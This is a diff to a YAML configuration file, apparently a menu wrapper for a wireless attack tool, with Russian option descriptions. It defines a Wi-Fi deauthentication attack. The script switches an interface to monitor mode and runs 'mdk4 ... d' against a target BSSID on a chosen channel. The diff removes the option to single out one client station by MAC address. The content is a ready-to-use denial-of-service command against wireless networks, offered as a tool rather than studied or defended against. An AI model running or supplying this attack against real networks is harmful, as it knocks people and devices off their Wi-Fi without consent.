@@ -20,13 +20,6 @@ arguments:
     multiple: true
     replacer: '#channel#'
     regex: '\d+'
-  s:
-    metavar: MAC
-    description: атаковать конкретного клиента (станцию)
-    default: 
-      -
-    replacer: '#station#'
-    regex: '^([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})$|^[0-9A-Fa-f]{12}$'
   brdk:
     description: использовать широковещательные запросы
     default:
@@ -43,7 +36,6 @@ mode:
     b: '{!r}'
     i: '{!r}'
     c: '{!r}'
-    s: '-S {!r}'
   join:
     b: ' '
     c: ','
@@ -56,5 +48,5 @@ script: |-
   sudo iw $interface set monitor control;
   sudo ip link set $interface up;
   echo #bssid# > ./temp.targets-deauth.txt;
-  sudo mdk4 wlan3 d #brdk# -b ./temp.targets-deauth.txt -c #channel# #station#;
+  sudo mdk4 wlan3 d #brdk# -b ./temp.targets-deauth.txt -c #channel#;
   rm ./temp.targets-deauth.txt
